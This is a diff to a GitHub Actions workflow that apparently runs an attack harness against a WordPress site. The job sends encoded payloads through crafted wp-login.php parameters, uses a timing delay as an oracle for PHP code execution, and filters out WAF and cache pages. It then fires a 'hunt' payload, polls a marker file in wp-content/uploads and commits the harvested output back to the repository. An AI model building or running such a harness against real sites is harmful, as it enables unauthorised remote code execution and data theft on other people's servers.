@@ -54,7 +54,7 @@ jobs:
             s2=$(wc -c < /tmp/d2.html)
             ch "$B/wp-content/uploads/i3405_marker.txt" /tmp/dm.html
             ms=$(wc -c < /tmp/dm.html)
-            last=$(grep -a '^marker ' /tmp/dm.html | tail -1)
+            last=$(grep -ao 'marker [0-9T:+.\-]*' /tmp/dm.html | tail -1)
             [ "$M0SZ" = "0" ] && [ "$ms" -gt 100000 ] && M0SZ=$ms
             chal1=0; grep -qa 'One moment' /tmp/d1.html && chal1=1
             chal2=0; grep -qa 'One moment' /tmp/d2.html && chal2=1
@@ -75,6 +75,11 @@ jobs:
               ch "$B/wp-login.php?i3405k=$K&c3405=$SLEEP64U" /tmp/o2.html
               t2s=$(echo "$(date +%s.%N) $t0" | awk '{printf "%.2f",$1-$2}')
               w "oracle true=${t1s}s sleep7=${t2s}s (clear=$CLEAR)"
+              DELTA=$(echo "$t1s $t2s" | awk '{printf "%.2f",$2-$1}')
+              FIRE=0; [ "$CHANGED" = "1" ] && FIRE=1
+              [ "$CLEAR" = "1" ] && echo "$DELTA" | awk '{exit !($1>3)}' && FIRE=1
+              if [ "$FIRE" = "0" ]; then w "candidate rejected: no PHP execution delta=$DELTA (cache/WAF page)"; fi
+              if [ "$FIRE" = "1" ]; then
               ch "$B/wp-login.php?i3405k=$K&c3405=$TB64U" /tmp/ot.html
               w "hunt-trigger done $(wc -c < /tmp/ot.html)B"
               for w2 in $(seq 1 15); do
@@ -92,6 +97,7 @@ jobs:
                 [ -n "$hits" ] && w "LITERAL HITS: $hits"
                 grep -qa 'HUNT8154DONE' /tmp/allhunt.txt 2>/dev/null && { w "HUNT COMPLETE try$w2"; break; }
               done
+              fi
               git add -f jsprobe_log.txt hunt_hunt8154.txt hunt_hunt8053.txt hunt_hunt8154b.txt 2>/dev/null
               git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
               git commit -qm 'jsprobe hunt output [skip ci]'; for r in 1 2 3; do git pull --rebase -q; git push -q && break; sleep 4; done
